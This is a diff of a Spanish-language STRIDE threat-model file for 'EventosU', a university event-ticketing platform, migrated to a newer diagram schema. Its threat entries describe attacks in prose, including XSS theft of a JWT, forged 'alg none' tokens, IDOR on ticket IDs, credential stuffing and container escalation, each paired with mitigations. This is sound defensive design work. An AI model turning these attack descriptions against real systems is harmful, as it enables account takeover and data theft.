+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "L0F7 QR y restablecimiento de contraseña (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
+            },
+            "target": {
+              "cell": "3ac9f8cc-9f17-548a-aa25-e62686740e5f"
+            },
+            "vertices": []
+          }
+        ]
       },
       {
         "title": "Nivel 1 - Componentes de EventosU",
         "thumbnail": "./public/content/images/thumbnail.stride.jpg",
         "diagramType": "STRIDE",
         "id": 1,
-        "diagramJson": {
-          "cells": [
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 170,
-                "height": 70
+        "version": "2.0",
+        "cells": [
+          {
+            "position": {
+              "x": 10,
+              "y": 8
+            },
+            "size": {
+              "width": 480,
+              "height": 735
+            },
+            "attrs": {
+              "label": {
+                "text": "B1 · Internet / dispositivos del usuario"
               },
-              "position": {
-                "x": 30,
-                "y": 40
-              },
-              "angle": 0,
-              "id": "69433893-3243-5a71-8f99-78c43c9e96f7",
-              "z": 1,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Visitante / Estudiante / Público"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
+              "body": {
+                "stroke": "#c0392b"
               }
             },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 170,
-                "height": 70
-              },
-              "position": {
-                "x": 30,
-                "y": 160
-              },
-              "angle": 0,
-              "id": "c2cd0154-aa30-5fa6-bfe7-c64a32f7a426",
-              "z": 2,
-              "hasOpenThreats": false,
+            "visible": true,
+            "shape": "trust-boundary-box",
+            "zIndex": -49,
+            "id": "d64ccad3-05e0-5f66-9fb1-6c1a4fdc3ca4",
+            "data": {
+              "type": "tm.BoundaryBox",
+              "name": "B1 · Internet / dispositivos del usuario",
               "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Organizador"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
+              "isTrustBoundary": true,
+              "hasOpenThreats": false
+            }
+          },
+          {
+            "position": {
+              "x": 570,
+              "y": 8
+            },
+            "size": {
+              "width": 300,
+              "height": 735
+            },
+            "attrs": {
+              "label": {
+                "text": "B2 · Nube EventosU: capa de aplicación"
+              },
+              "body": {
+                "stroke": "#c0392b"
               }
             },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 170,
-                "height": 70
-              },
-              "position": {
-                "x": 30,
-                "y": 290
-              },
-              "angle": 0,
-              "id": "0f0f08eb-b906-54de-92ad-06931ae4ca6c",
-              "z": 3,
-              "hasOpenThreats": false,
+            "visible": true,
+            "shape": "trust-boundary-box",
+            "zIndex": -48,
+            "id": "ddd47565-68a5-5aa3-8074-4643167799ef",
+            "data": {
+              "type": "tm.BoundaryBox",
+              "name": "B2 · Nube EventosU: capa de aplicación",
               "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Administrador"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
+              "isTrustBoundary": true,
+              "hasOpenThreats": false
+            }
+          },
+          {
+            "position": {
+              "x": 980,
+              "y": 105
+            },
+            "size": {
+              "width": 230,
+              "height": 590
+            },
+            "attrs": {
+              "label": {
+                "text": "B3 · Nube EventosU: capa de datos"
+              },
+              "body": {
+                "stroke": "#c0392b"
               }
             },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 170,
-                "height": 70
-              },
-              "position": {
-                "x": 30,
-                "y": 640
-              },
-              "angle": 0,
-              "id": "1ec7847c-2d37-5522-9a8a-9e48b55cd31f",
-              "z": 4,
-              "hasOpenThreats": false,
+            "visible": true,
+            "shape": "trust-boundary-box",
+            "zIndex": -47,
+            "id": "0b7546f8-3c81-5661-a99f-49203b4b80db",
+            "data": {
+              "type": "tm.BoundaryBox",
+              "name": "B3 · Nube EventosU: capa de datos",
               "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Personal de Puerta"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
+              "isTrustBoundary": true,
+              "hasOpenThreats": false
+            }
+          },
+          {
+            "position": {
+              "x": 1260,
+              "y": 8
+            },
+            "size": {
+              "width": 230,
+              "height": 520
+            },
+            "attrs": {
+              "label": {
+                "text": "B4 · Terceros (externos)"
+              },
+              "body": {
+                "stroke": "#c0392b"
               }
             },
-            {
-              "type": "tm.Process",
-              "size": {
-                "width": 170,
-                "height": 90
-              },
-              "position": {
-                "x": 290,
-                "y": 60
-              },
-              "angle": 0,
-              "id": "e32621c9-d812-50a0-9b00-813bab8e7ec0",
-              "z": 5,
-              "hasOpenThreats": true,
+            "visible": true,
+            "shape": "trust-boundary-box",
+            "zIndex": -46,
+            "id": "6698e812-7d86-50ca-a1c4-160b563170d9",
+            "data": {
+              "type": "tm.BoundaryBox",
+              "name": "B4 · Terceros (externos)",
               "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Sitio web React (SPA en el navegador)"
-                },
-                ".element-text": {
-                  "class": "element-text hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T17 · El token JWT se guarda en el almacenamiento del navegador (S4)…",
-                  "type": "Information disclosure",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] El token JWT se guarda en el almacenamiento del navegador (S4). Una dependencia de npm vulnerable o un campo sin escapar permite un XSS que lee el token y lo envía al atacante, quien suplanta al usuario durante toda la vigencia del token.",
-                  "mitigation": "[Mitigar] Mover el token a cookie HttpOnly + Secure + SameSite=Strict (o token de acceso de 15 min en memoria con refresh en cookie HttpOnly); Content-Security-Policy estricta; escape contextual de salida; SCA en CI para bloquear dependencias con vulnerabilidades altas. (ASVS V8.2.2, V14.4.3, V14.2.1, V5.3.3)"
-                }
-              ],
-              "handlesCardPayment": false
+              "isTrustBoundary": true,
+              "hasOpenThreats": false
+            }
+          },
+          {
+            "position": {
+              "x": 30,
+              "y": 40
             },
-            {
-              "type": "tm.Process",
-              "size": {
-                "width": 170,
-                "height": 90
-              },
-              "position": {
-                "x": 290,
-                "y": 290
-              },
-              "angle": 0,
-              "id": "94d8da0b-b543-5288-8e2e-f75b9b3ce5fc",
-              "z": 6,
-              "hasOpenThreats": true,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Panel de administración (/admin)"
-                },
-                ".element-text": {
-                  "class": "element-text hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "Medium",
-                  "title": "T12 · Un administrador cambia el rol de un usuario a organizador, crea entra…",
-                  "type": "Repudiation",
-                  "description": "[Riesgo Medio · Impacto Media × Probabilidad Media] Un administrador cambia el rol de un usuario a organizador, crea entradas de cortesía o borra inscripciones desde /admin y después niega haberlo hecho; como los logs no registran el actor y pueden ser modificados (supuesto S3), no hay forma de probar quién lo hizo.",
-                  "mitigation": "[Mitigar] Registrar cada acción administrativa (quién, qué, objeto, valor anterior/nuevo, IP, hora) en un servicio de logs append-only con retención de 12 meses y acceso restringido; alertar en cambios de rol; acceso de solo lectura al log para la propia API. (ASVS V7.2.1, V7.3.3, V4.3.1)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T23 · El panel /admin comparte el login con usuarios normales (S6) y la auto…",
-                  "type": "Elevation of privilege",
-                  "description": "[Riesgo Crítico · Impacto Alta × Probabilidad Alta] El panel /admin comparte el login con usuarios normales (S6) y la autorización se apoya en el claim 'rol' del JWT. Un estudiante forja un JWT con 'rol: admin' (alg none o secreto HS256 débil) o llama directamente a /api/admin/* con su token; obtiene gestión de usuarios y roles y todos los reportes.",
-                  "mitigation": "[Mitigar] Autorizar en el servidor por rol leído de la BD (no del claim) en cada endpoint /admin; JWT firmado con RS256/ES256 con algoritmo fijado en el servidor y claves rotadas; MFA obligatorio para administradores; restringir /admin por IP/VPN o dominio separado; pruebas de acceso vertical (usuario normal contra /admin) en DAST. (ASVS V4.1.1, V4.3.1, V3.5.3, V13.1.4)"
-                }
-              ],
-              "handlesCardPayment": false
+            "size": {
+              "width": 170,
+              "height": 70
             },
-            {
-              "type": "tm.Process",
-              "size": {
-                "width": 170,
-                "height": 90
+            "attrs": {
+              "text": {
+                "text": "Visitante / Estudiante / Público"
               },
-              "position": {
-                "x": 290,
-                "y": 620
-              },
-              "angle": 0,
-              "id": "cbdba3a9-3bf4-5978-83be-b3672edff94e",
-              "z": 7,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "App de Puerta (móvil)"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              },
-              "handlesCardPayment": false
-            },
-            {
-              "type": "tm.Process",
-              "size": {
-                "width": 170,
-                "height": 80
-              },
-              "position": {
-                "x": 620,
-                "y": 40
-              },
-              "angle": 0,
-              "id": "eb87ea65-8904-5cd3-887e-03f0e6e4c5a1",
-              "z": 8,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "CDN (archivos estáticos React)"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              },
-              "handlesCardPayment": false
-            },
-            {
-              "type": "tm.Process",
-              "size": {
-                "width": 170,
-                "height": 110
-              },
-              "position": {
-                "x": 640,
-                "y": 330
-              },
-              "angle": 0,
-              "id": "049f3edf-5517-581b-815a-6e257216b075",
-              "z": 9,
-              "hasOpenThreats": true,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "API Node.js (contenedor en la nube)"
-                },
-                ".element-text": {
-                  "class": "element-text hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T05 · Un atacante con listas de credenciales filtradas automatiza intentos d…",
-                  "type": "Spoofing",
-                  "description": "[Riesgo Alto · Impacto Media × Probabilidad Alta] Un atacante con listas de credenciales filtradas automatiza intentos de login con correo y contraseña contra la API; toma cuentas de estudiantes que reutilizan contraseñas y, si acierta con un organizador, accede a la lista de inscritos.",
-                  "mitigation": "[Mitigar] Rate limiting por IP y por cuenta con bloqueo progresivo, rechazo de contraseñas filtradas (listas de contraseñas comprometidas), MFA obligatorio para organizador y administrador, y preferir el login institucional con MFA de Entra. (ASVS V2.2.1, V2.1.1, V2.4.1)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T16 · Un estudiante autenticado cambia el ID numérico en GET /api/entradas/1…",
-                  "type": "Information disclosure",
-                  "description": "[Riesgo Crítico · Impacto Alta × Probabilidad Alta] Un estudiante autenticado cambia el ID numérico en GET /api/entradas/1042 y obtiene el QR, nombre y correo de otro inscrito (IDOR); con el QR ajeno puede entrar al evento antes que su dueño o venderlo.",
-                  "mitigation": "[Mitigar] En cada endpoint de inscripción/entrada, filtrar por el usuario de la sesión en la consulta (WHERE usuario_id = sesión) o validar propiedad; usar UUID v4 no secuenciales como identificadores externos; responder 404 (no 403) para recursos ajenos; pruebas de autorización con dos usuarios en CI. (ASVS V4.2.1, V4.1.1, V13.1.4)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "Medium",
-                  "title": "T18 · Ante un error, la API devuelve el stack trace y fragmentos de la consu…",
-                  "type": "Information disclosure",
-                  "description": "[Riesgo Medio · Impacto Media × Probabilidad Media] Ante un error, la API devuelve el stack trace y fragmentos de la consulta SQL, y escribe en los logs el JWT y el contenido del QR; un atacante que provoca errores obtiene la estructura de la BD y alguien con acceso a los logs puede reutilizar tokens.",
-                  "mitigation": "[Mitigar] Manejador global de errores con mensajes genéricos y un ID de correlación; NODE_ENV=production; lista de campos prohibidos en logs (tokens, contraseñas, QR); revisión con SAST de llamadas a console.log con datos sensibles. (ASVS V7.4.1, V7.1.1)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T20 · El día que se abren las inscripciones a un concierto popular, un ataca…",
-                  "type": "Denial of service",
-                  "description": "[Riesgo Alto · Impacto Media × Probabilidad Alta] El día que se abren las inscripciones a un concierto popular, un atacante o bots de reventa inundan /login, /inscripciones y la creación de sesiones de pago con miles de peticiones por segundo; la API y la BD se saturan y los estudiantes legítimos no pueden inscribirse.",
-                  "mitigation": "[Mitigar] WAF/CDN delante de la API con límites por IP, rate limiting por usuario en inscripción y pago, captcha o prueba de trabajo en picos, caché del catálogo en el CDN, autoescalado con tope y cola de espera para inscripciones. (ASVS V11.1.4, V13.1.1)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T25 · Un atacante explota una vulnerabilidad en una dependencia de la API (R…",
-                  "type": "Elevation of privilege",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] Un atacante explota una vulnerabilidad en una dependencia de la API (RCE) y, como el contenedor corre como root con una cuenta de servicio de nube de permisos amplios, pasa a leer el bucket y la BD y a obtener secretos de otras integraciones.",
-                  "mitigation": "[Mitigar] Imagen mínima ejecutada como usuario no root con sistema de archivos de solo lectura; rol de nube con mínimo privilegio (solo los objetos y tablas necesarios); SCA continuo (Dependency-Check/Dependency-Track) con SBOM; verificar la configuración del contenedor con IaC (Checkov). (ASVS V14.2.1, V4.1.3, V14.1.3)"
-                }
-              ],
-              "handlesCardPayment": false,
-              "providesAuthentication": true
-            },
-            {
-              "type": "tm.Store",
-              "size": {
-                "width": 170,
-                "height": 70
-              },
-              "position": {
-                "x": 1010,
-                "y": 140
-              },
-              "angle": 0,
-              "id": "539defb0-da23-5f32-a438-24dd25662ece",
-              "z": 10,
-              "hasOpenThreats": true,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "PostgreSQL (usuarios, eventos, inscripciones, pagos)"
-                },
-                ".element-text": {
-                  "class": "element-text hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T19 · Un snapshot o respaldo de la base de datos queda sin cifrar o la insta…",
-                  "type": "Information disclosure",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] Un snapshot o respaldo de la base de datos queda sin cifrar o la instancia PostgreSQL es alcanzable desde internet con credenciales débiles; un atacante lee usuarios, correos, carnés y registros de pago.",
-                  "mitigation": "[Mitigar] Instancia en subred privada sin IP pública, grupo de seguridad que solo permite al servicio de la API, cifrado en reposo y de respaldos, TLS obligatorio, credenciales de BD en gestor de secretos y rotadas; verificar la plantilla de IaC con Checkov antes de desplegar. (ASVS V8.3.4, V9.2.1, V6.4.1)"
-                }
-              ],
-              "storesCredentials": true,
-              "isEncrypted": true
-            },
-            {
-              "type": "tm.Store",
-              "size": {
-                "width": 170,
-                "height": 70
-              },
-              "position": {
-                "x": 1010,
-                "y": 560
-              },
-              "angle": 0,
-              "id": "3e50ab27-1999-5ae8-9365-8f1170585fcc",
-              "z": 11,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Bucket de objetos (afiches y CSV)"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              },
-              "storesCredentials": false,
-              "isEncrypted": false
-            },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 170,
-                "height": 70
-              },
-              "position": {
-                "x": 1290,
-                "y": 40
-              },
-              "angle": 0,
-              "id": "f7e479f9-b173-5d44-a4de-5bc2baf1aa09",
-              "z": 12,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Microsoft Entra ID (OAuth 2.0)"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
               }
             },
-            {
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 5,
+            "id": "69433893-3243-5a71-8f99-78c43c9e96f7",
+            "data": {
               "type": "tm.Actor",
-              "size": {
-                "width": 170,
-                "height": 70
-              },
-              "position": {
-                "x": 1290,
-                "y": 250
-              },
-              "angle": 0,
-              "id": "51964332-d2fb-58f3-8696-c6643a7fc642",
-              "z": 13,
-              "hasOpenThreats": false,
+              "name": "Visitante / Estudiante / Público",
               "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Pasarela de pagos"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              },
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
               "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 30,
+              "y": 160
             },
-            {
+            "size": {
+              "width": 170,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Organizador"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 6,
+            "id": "c2cd0154-aa30-5fa6-bfe7-c64a32f7a426",
+            "data": {
               "type": "tm.Actor",
-              "size": {
-                "width": 170,
-                "height": 70
-              },
-              "position": {
-                "x": 1290,
-                "y": 420
-              },
-              "angle": 0,
-              "id": "70049910-3fba-5245-8eee-4adfa59e6508",
-              "z": 14,
-              "hasOpenThreats": true,
+              "name": "Organizador",
               "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Servicio de correo"
-                },
-                ".element-text": {
-                  "class": "element-text hasOpenThreats isInScope"
-                }
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 30,
+              "y": 290
+            },
+            "size": {
+              "width": 170,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Administrador"
               },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 7,
+            "id": "0f0f08eb-b906-54de-92ad-06931ae4ca6c",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Administrador",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 30,
+              "y": 640
+            },
+            "size": {
+              "width": 170,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Personal de Puerta"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 8,
+            "id": "1ec7847c-2d37-5522-9a8a-9e48b55cd31f",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Personal de Puerta",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 290,
+              "y": 60
+            },
+            "size": {
+              "width": 170,
+              "height": 90
+            },
+            "attrs": {
+              "text": {
+                "text": "Sitio web React (SPA en el navegador)"
+              },
+              "body": {
+                "stroke": "red",
+                "strokeWidth": 3,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "process",
+            "zIndex": 9,
+            "id": "e32621c9-d812-50a0-9b00-813bab8e7ec0",
+            "data": {
+              "type": "tm.Process",
+              "name": "Sitio web React (SPA en el navegador)",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T17 - El token JWT se guarda en el almacenamiento del navegador (S4)...",
+                  "type": "Information disclosure",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] El token JWT se guarda en el almacenamiento del navegador (S4). Una dependencia de npm vulnerable o un campo sin escapar permite un XSS que lee el token y lo envía al atacante, quien suplanta al usuario durante toda la vigencia del token.",
+                  "mitigation": "[Mitigar] Mover el token a cookie HttpOnly + Secure + SameSite=Strict (o token de acceso de 15 min en memoria con refresh en cookie HttpOnly); Content-Security-Policy estricta; escape contextual de salida; SCA en CI para bloquear dependencias con vulnerabilidades altas. (ASVS V8.2.2, V14.4.3, V14.2.1, V5.3.3)",
+                  "modelType": "STRIDE",
+                  "id": "62cfcfec-d723-50a4-88b8-87d3a8ecefb3"
+                }
+              ],
+              "hasOpenThreats": true,
+              "handlesCardPayment": false,
+              "handlesGoodsOrServices": false,
+              "isWebApplication": true,
+              "privilegeLevel": ""
+            }
+          },
+          {
+            "position": {
+              "x": 290,
+              "y": 290
+            },
+            "size": {
+              "width": 170,
+              "height": 90
+            },
+            "attrs": {
+              "text": {
+                "text": "Panel de administración (/admin)"
+              },
+              "body": {
+                "stroke": "red",
+                "strokeWidth": 3,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "process",
+            "zIndex": 10,
+            "id": "94d8da0b-b543-5288-8e2e-f75b9b3ce5fc",
+            "data": {
+              "type": "tm.Process",
+              "name": "Panel de administración (/admin)",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "Medium",
+                  "title": "T12 - Un administrador cambia el rol de un usuario a organizador, crea entra...",
+                  "type": "Repudiation",
+                  "description": "[Riesgo Medio | Impacto Media x Probabilidad Media] Un administrador cambia el rol de un usuario a organizador, crea entradas de cortesía o borra inscripciones desde /admin y después niega haberlo hecho; como los logs no registran el actor y pueden ser modificados (supuesto S3), no hay forma de probar quién lo hizo.",
+                  "mitigation": "[Mitigar] Registrar cada acción administrativa (quién, qué, objeto, valor anterior/nuevo, IP, hora) en un servicio de logs append-only con retención de 12 meses y acceso restringido; alertar en cambios de rol; acceso de solo lectura al log para la propia API. (ASVS V7.2.1, V7.3.3, V4.3.1)",
+                  "modelType": "STRIDE",
+                  "id": "19f42805-b631-5a41-8e94-c3a482248ce8"
+                },
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T23 - El panel /admin comparte el login con usuarios normales (S6) y la auto...",
+                  "type": "Elevation of privilege",
+                  "description": "[Riesgo Crítico | Impacto Alta x Probabilidad Alta] El panel /admin comparte el login con usuarios normales (S6) y la autorización se apoya en el claim 'rol' del JWT. Un estudiante forja un JWT con 'rol: admin' (alg none o secreto HS256 débil) o llama directamente a /api/admin/* con su token; obtiene gestión de usuarios y roles y todos los reportes.",
+                  "mitigation": "[Mitigar] Autorizar en el servidor por rol leído de la BD (no del claim) en cada endpoint /admin; JWT firmado con RS256/ES256 con algoritmo fijado en el servidor y claves rotadas; MFA obligatorio para administradores; restringir /admin por IP/VPN o dominio separado; pruebas de acceso vertical (usuario normal contra /admin) en DAST. (ASVS V4.1.1, V4.3.1, V3.5.3, V13.1.4)",
+                  "modelType": "STRIDE",
+                  "id": "f6aae883-481c-54cf-9bcf-37a516718832"
+                }
+              ],
+              "hasOpenThreats": true,
+              "handlesCardPayment": false,
+              "handlesGoodsOrServices": false,
+              "isWebApplication": true,
+              "privilegeLevel": ""
+            }
+          },
+          {
+            "position": {
+              "x": 290,
+              "y": 620
+            },
+            "size": {
+              "width": 170,
+              "height": 90
+            },
+            "attrs": {
+              "text": {
+                "text": "App de Puerta (móvil)"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "process",
+            "zIndex": 11,
+            "id": "cbdba3a9-3bf4-5978-83be-b3672edff94e",
+            "data": {
+              "type": "tm.Process",
+              "name": "App de Puerta (móvil)",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "handlesCardPayment": false,
+              "handlesGoodsOrServices": false,
+              "isWebApplication": false,
+              "privilegeLevel": ""
+            }
+          },
+          {
+            "position": {
+              "x": 620,
+              "y": 40
+            },
+            "size": {
+              "width": 170,
+              "height": 80
+            },
+            "attrs": {
+              "text": {
+                "text": "CDN (archivos estáticos React)"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "process",
+            "zIndex": 12,
+            "id": "eb87ea65-8904-5cd3-887e-03f0e6e4c5a1",
+            "data": {
+              "type": "tm.Process",
+              "name": "CDN (archivos estáticos React)",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "handlesCardPayment": false,
+              "handlesGoodsOrServices": false,
+              "isWebApplication": false,
+              "privilegeLevel": ""
+            }
+          },
+          {
+            "position": {
+              "x": 640,
+              "y": 330
+            },
+            "size": {
+              "width": 170,
+              "height": 110
+            },
+            "attrs": {
+              "text": {
+                "text": "API Node.js (contenedor en la nube)"
+              },
+              "body": {
+                "stroke": "red",
+                "strokeWidth": 3,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "process",
+            "zIndex": 13,
+            "id": "049f3edf-5517-581b-815a-6e257216b075",
+            "data": {
+              "type": "tm.Process",
+              "name": "API Node.js (contenedor en la nube)",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T05 - Un atacante con listas de credenciales filtradas automatiza intentos d...",
+                  "type": "Spoofing",
+                  "description": "[Riesgo Alto | Impacto Media x Probabilidad Alta] Un atacante con listas de credenciales filtradas automatiza intentos de login con correo y contraseña contra la API; toma cuentas de estudiantes que reutilizan contraseñas y, si acierta con un organizador, accede a la lista de inscritos.",
+                  "mitigation": "[Mitigar] Rate limiting por IP y por cuenta con bloqueo progresivo, rechazo de contraseñas filtradas (listas de contraseñas comprometidas), MFA obligatorio para organizador y administrador, y preferir el login institucional con MFA de Entra. (ASVS V2.2.1, V2.1.1, V2.4.1)",
+                  "modelType": "STRIDE",
+                  "id": "2f6caf66-71a7-5c0b-a06f-233279804e08"
+                },
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T16 - Un estudiante autenticado cambia el ID numérico en GET /api/entradas/1...",
+                  "type": "Information disclosure",
+                  "description": "[Riesgo Crítico | Impacto Alta x Probabilidad Alta] Un estudiante autenticado cambia el ID numérico en GET /api/entradas/1042 y obtiene el QR, nombre y correo de otro inscrito (IDOR); con el QR ajeno puede entrar al evento antes que su dueño o venderlo.",
+                  "mitigation": "[Mitigar] En cada endpoint de inscripción/entrada, filtrar por el usuario de la sesión en la consulta (WHERE usuario_id = sesión) o validar propiedad; usar UUID v4 no secuenciales como identificadores externos; responder 404 (no 403) para recursos ajenos; pruebas de autorización con dos usuarios en CI. (ASVS V4.2.1, V4.1.1, V13.1.4)",
+                  "modelType": "STRIDE",
+                  "id": "8d98c1d2-5fcb-5686-ab14-1dad5264234a"
+                },
+                {
+                  "status": "Open",
+                  "severity": "Medium",
+                  "title": "T18 - Ante un error, la API devuelve el stack trace y fragmentos de la consu...",
+                  "type": "Information disclosure",
+                  "description": "[Riesgo Medio | Impacto Media x Probabilidad Media] Ante un error, la API devuelve el stack trace y fragmentos de la consulta SQL, y escribe en los logs el JWT y el contenido del QR; un atacante que provoca errores obtiene la estructura de la BD y alguien con acceso a los logs puede reutilizar tokens.",
+                  "mitigation": "[Mitigar] Manejador global de errores con mensajes genéricos y un ID de correlación; NODE_ENV=production; lista de campos prohibidos en logs (tokens, contraseñas, QR); revisión con SAST de llamadas a console.log con datos sensibles. (ASVS V7.4.1, V7.1.1)",
+                  "modelType": "STRIDE",
+                  "id": "c8b7307a-2f78-5f24-b060-ec6e30929ff4"
+                },
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T20 - El día que se abren las inscripciones a un concierto popular, un ataca...",
+                  "type": "Denial of service",
+                  "description": "[Riesgo Alto | Impacto Media x Probabilidad Alta] El día que se abren las inscripciones a un concierto popular, un atacante o bots de reventa inundan /login, /inscripciones y la creación de sesiones de pago con miles de peticiones por segundo; la API y la BD se saturan y los estudiantes legítimos no pueden inscribirse.",
